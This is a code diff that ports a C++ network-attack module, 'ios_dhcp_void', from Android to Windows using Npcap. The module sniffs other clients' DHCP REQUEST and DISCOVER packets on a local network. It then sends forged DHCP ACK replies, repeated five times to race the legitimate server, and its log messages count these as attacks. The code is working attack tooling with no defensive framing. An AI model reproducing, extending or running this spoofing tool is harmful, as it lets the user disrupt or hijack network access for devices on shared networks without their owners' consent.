@@ -1,11 +1,8 @@
 #include "ios_dhcp_void.h"
-#include <android/log.h>
-#include <cstring>
-#include <thread>
-#include <mutex>
-#include <atomic>
-#include <vector>
-#include <map>
+#include "platform/platform_compat.h"
+#ifdef _WIN32
+#include "platform/win_pcap_wrapper.h"
+#else
 #include <sys/socket.h>
 #include <sys/ioctl.h>
 #include <net/if.h>
@@ -17,11 +14,17 @@
 #include <arpa/inet.h>
 #include <unistd.h>
 #include <errno.h>
-#include <pthread.h>
+#endif
+#include <cstring>
+#include <thread>
+#include <mutex>
+#include <atomic>
+#include <vector>
+#include <map>
 
 #define LOG_TAG "IOSDHCPVoid"
-#define LOGD(...) __android_log_print(ANDROID_LOG_DEBUG, LOG_TAG, __VA_ARGS__)
-#define LOGE(...) __android_log_print(ANDROID_LOG_ERROR, LOG_TAG, __VA_ARGS__)
+#define LOGD(...) HARPY_LOGD(LOG_TAG, __VA_ARGS__)
+#define LOGE(...) HARPY_LOGE(LOG_TAG, __VA_ARGS__)
 
 // DHCP header (BOOTP) — packed for raw socket use
 #pragma pack(push, 1)
@@ -257,6 +260,88 @@ static int build_dhcp_ack_packet(uint8_t *buffer, int buf_size,
     return total_len;
 }
 
+// Parse a raw Ethernet frame for a DHCP REQUEST/DISCOVER
+static int parse_dhcp_request_frame(const uint8_t *sniff_buf, int n,
+                                    uint8_t *client_mac_out, uint32_t *xid_out, uint32_t *client_ip_out) {
+    if (n < static_cast<int>(sizeof(struct ether_header) + sizeof(struct iphdr) + sizeof(struct udphdr))) {
+        return -1;
+    }
+
+    const struct ether_header *eth = reinterpret_cast<const struct ether_header *>(sniff_buf);
+    if (ntohs(eth->ether_type) != ETHERTYPE_IP) return -1;
+
+    const struct iphdr *ip = reinterpret_cast<const struct iphdr *>(sniff_buf + sizeof(struct ether_header));
+    if (ip->protocol != IPPROTO_UDP) return -1;
+
+    int ip_hdr_len = ip->ihl * 4;
+    const struct udphdr *udp = reinterpret_cast<const struct udphdr *>(reinterpret_cast<const uint8_t *>(ip) + ip_hdr_len);
+
+    if (ntohs(udp->source) != 68 && ntohs(udp->dest) != 67) return -1;
+
+    const uint8_t *dhcp_raw = reinterpret_cast<const uint8_t *>(udp) + sizeof(struct udphdr);
+    int dhcp_avail = n - (static_cast<int>(sizeof(struct ether_header)) + ip_hdr_len + static_cast<int>(sizeof(struct udphdr)));
+    if (dhcp_avail < static_cast<int>(sizeof(struct dhcp_packet)) - 312) return -1;
+
+    const struct dhcp_packet *dhcp = reinterpret_cast<const struct dhcp_packet *>(dhcp_raw);
+    if (ntohl(dhcp->magic_cookie) != 0x63825363) return -1;
+    if (dhcp->op != 1) return -1;
+
+    int msg_type = -1;
+    {
+        const uint8_t *opts = dhcp->options;
+        int max_opt = dhcp_avail - (static_cast<int>(sizeof(struct dhcp_packet)) - static_cast<int>(sizeof(dhcp->options)));
+        if (max_opt > 312) max_opt = 312;
+        if (max_opt < 0) max_opt = 0;
+
+        int o = 0;
+        while (o < max_opt) {
+            uint8_t code = opts[o];
+            if (code == 255) break;
+            if (code == 0) { o++; continue; }
+            if (o + 1 >= max_opt) break;
+            uint8_t len = opts[o + 1];
+            if (code == 53 && len == 1 && o + 2 < max_opt) {
+                msg_type = opts[o + 2];
+            }
+            o += 2 + len;
+        }
+    }
+
+    if (msg_type == 3 || msg_type == 1) {
+        memcpy(client_mac_out, dhcp->chaddr, 6);
+        *xid_out = dhcp->xid;
+        *client_ip_out = dhcp->ciaddr;
+
+        if (*client_ip_out == 0) {
+            *client_ip_out = ip->saddr;
+        }
+
+        LOGD("Captured DHCP %s: MAC=%02x:%02x:%02x:%02x:%02x:%02x XID=0x%x CIADDR=%s",
+             msg_type == 3 ? "REQUEST" : "DISCOVER",
+             client_mac_out[0], client_mac_out[1], client_mac_out[2],
+             client_mac_out[3], client_mac_out[4], client_mac_out[5],
+             ntohl(dhcp->xid), inet_ntoa(*(struct in_addr *)&dhcp->ciaddr));
+        return n;
+    }
+    return -1;
+}
+
+#ifdef _WIN32
+static harpy_pcap_t *g_void_pcap = nullptr;
+
+static int sniff_dhcp_request_win(harpy_pcap_t *pcap, uint8_t *client_mac_out, uint32_t *xid_out, uint32_t *client_ip_out) {
+    while (!g_void_stop) {
+        const uint8_t *data = nullptr;
+        int len = 0;
+        int ret = win_pcap_next(pcap, &data, &len);
+        if (ret == 0) continue;
+        if (ret < 0) return -1;
+        int parsed = parse_dhcp_request_frame(data, len, client_mac_out, xid_out, client_ip_out);
+        if (parsed > 0) return parsed;
+    }
+    return -1;
+}
+#else
 // Sniff a DHCP packet and extract XID + client MAC
 static int sniff_dhcp_request(int raw_sock, uint8_t *client_mac_out, uint32_t *xid_out, uint32_t *client_ip_out) {
     uint8_t sniff_buf[2048];
@@ -273,81 +358,25 @@ static int sniff_dhcp_request(int raw_sock, uint8_t *client_mac_out, uint32_t *x
             return -1;
         }
 
-        // Parse Ethernet header
-        struct ether_header *eth = (struct ether_header *)sniff_buf;
-        if (ntohs(eth->ether_type) != ETHERTYPE_IP) continue;
-
-        // Parse IP header
-        struct iphdr *ip = (struct iphdr *)(sniff_buf + sizeof(struct ether_header));
-        if (ip->protocol != IPPROTO_UDP) continue;
-
-        int ip_hdr_len = ip->ihl * 4;
-        struct udphdr *udp = (struct udphdr *)((uint8_t *)ip + ip_hdr_len);
-
-        // Check for DHCP traffic: source port 68 or dest port 67
-        if (ntohs(udp->source) != 68 && ntohs(udp->dest) != 67) continue;
-
-        // Parse DHCP
-        uint8_t *dhcp_raw = (uint8_t *)udp + sizeof(struct udphdr);
-        int dhcp_avail = n - (sizeof(struct ether_header) + ip_hdr_len + sizeof(struct udphdr));
-        if (dhcp_avail < (int)sizeof(struct dhcp_packet) - 312) continue;
-
-        struct dhcp_packet *dhcp = (struct dhcp_packet *)dhcp_raw;
-        if (ntohl(dhcp->magic_cookie) != 0x63825363) continue;
-        if (dhcp->op != 1) continue; // Must be BOOTREQUEST
-
-        // Extract DHCP message type from options
-        int msg_type = -1;
-        {
-            uint8_t *opts = dhcp->options;
-            // Max options = actual received bytes after fixed header, capped at 312
-            int max_opt = dhcp_avail - (sizeof(struct dhcp_packet) - sizeof(dhcp->options));
-            if (max_opt > 312) max_opt = 312;
-            if (max_opt < 0) max_opt = 0;
-
-            int o = 0;
-            while (o < max_opt) {
-                uint8_t code = opts[o];
-                if (code == 255) break; // End
-                if (code == 0) { o++; continue; } // Pad
-                if (o + 1 >= max_opt) break;
-                uint8_t len = opts[o + 1];
-                if (code == 53 && len == 1 && o + 2 < max_opt) {
-                    msg_type = opts[o + 2];
-                }
-                o += 2 + len;
-            }
-        }
-
-        // Accept DHCP REQUEST (type 3) or DHCP DISCOVER (type 1)
-        // Also accept DHCP INFORM (type 8) and DHCP RENEWAL which uses REQUEST
-        if (msg_type == 3 || msg_type == 1) {
-            memcpy(client_mac_out, dhcp->chaddr, 6);
-            *xid_out = dhcp->xid;
-            *client_ip_out = dhcp->ciaddr;
-
-            // If ciaddr is 0, use yiaddr from the packet or client IP from IP header
-            if (*client_ip_out == 0) {
-                *client_ip_out = ip->saddr;
-            }
-
-            LOGD("Captured DHCP %s: MAC=%02x:%02x:%02x:%02x:%02x:%02x XID=0x%x CIADDR=%s",
-                 msg_type == 3 ? "REQUEST" : "DISCOVER",
-                 client_mac_out[0], client_mac_out[1], client_mac_out[2],
-                 client_mac_out[3], client_mac_out[4], client_mac_out[5],
-                 ntohl(dhcp->xid), inet_ntoa(*(struct in_addr *)&dhcp->ciaddr));
-            return n;
-        }
+        int parsed = parse_dhcp_request_frame(sniff_buf, n, client_mac_out, xid_out, client_ip_out);
+        if (parsed > 0) return parsed;
     }
     return -1;
 }
+#endif
 
 // The main void thread
 static void ios_dhcp_void_thread_func() {
     LOGD("iOS DHCP void thread starting on interface: %s", g_current_rule.interface_name.c_str());
 
-    g_current_rule.interface_name.c_str();
-
+#ifdef _WIN32
+    std::string err;
+    g_void_pcap = win_pcap_open(g_current_rule.interface_name.c_str(), "udp and (port 67 or port 68)", 500, &err);
+    if (!g_void_pcap) {
+        LOGE("Failed to open Npcap on %s: %s", g_current_rule.interface_name.c_str(), err.c_str());
+        return;
+    }
+#else
     // Create raw socket for sniffing on the interface
     g_void_raw_sock = socket(AF_PACKET, SOCK_RAW, htons(ETHERTYPE_IP));
     if (g_void_raw_sock < 0) {
@@ -371,6 +400,7 @@ static void ios_dhcp_void_thread_func() {
     tv.tv_sec = 2;
     tv.tv_usec = 0;
     setsockopt(g_void_raw_sock, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+#endif
 
     LOGD("iOS DHCP void listening for DHCP requests on %s...", g_current_rule.interface_name.c_str());
 
@@ -380,7 +410,11 @@ static void ios_dhcp_void_thread_func() {
     int attack_count = 0;
 
     while (!g_void_stop) {
+#ifdef _WIN32
+        int result = sniff_dhcp_request_win(g_void_pcap, client_mac, &xid, &client_ip);
+#else
         int result = sniff_dhcp_request(g_void_raw_sock, client_mac, &xid, &client_ip);
+#endif
         if (result < 0) {
             if (g_void_stop) break;
             continue;
@@ -418,6 +452,16 @@ static void ios_dhcp_void_thread_func() {
         }
 
         // Fire it 5 times quickly to beat the legitimate server
+#ifdef _WIN32
+        for (int i = 0; i < 5; i++) {
+            if (win_pcap_send(g_void_pcap, packet_buf, pkt_len)) {
+                LOGD("  -> Fired void ACK #%d (%d bytes)", i + 1, pkt_len);
+            } else {
+                LOGE("  -> Failed void ACK #%d via Npcap", i + 1);
+            }
+            usleep(50000);
+        }
+#else
         struct sockaddr_ll dest;
         memset(&dest, 0, sizeof(dest));
         dest.sll_family = AF_PACKET;
@@ -436,6 +480,7 @@ static void ios_dhcp_void_thread_func() {
             }
             usleep(50000); // 50ms between shots
         }
+#endif
 
         attack_count++;
         LOGD("✓ DHCP void attack #%d complete for %s", attack_count, sniffed_mac_str.c_str());
@@ -444,8 +489,15 @@ static void ios_dhcp_void_thread_func() {
         usleep(100000);
     }
 
+#ifdef _WIN32
+    if (g_void_pcap) {
+        win_pcap_close(g_void_pcap);
+        g_void_pcap = nullptr;
+    }
+#else
     close(g_void_raw_sock);
     g_void_raw_sock = -1;
+#endif
     LOGD("iOS DHCP void thread stopped. Total attacks: %d", attack_count);
 }
 
@@ -489,10 +541,12 @@ void ios_dhcp_void_stop() {
     if (!g_void_active.load()) return;
 
     g_void_stop = true;
+#ifndef _WIN32
     if (g_void_raw_sock >= 0) {
         close(g_void_raw_sock);
         g_void_raw_sock = -1;
     }
+#endif
     if (g_void_thread && g_void_thread->joinable()) {
         g_void_thread->join();
         delete g_void_thread;
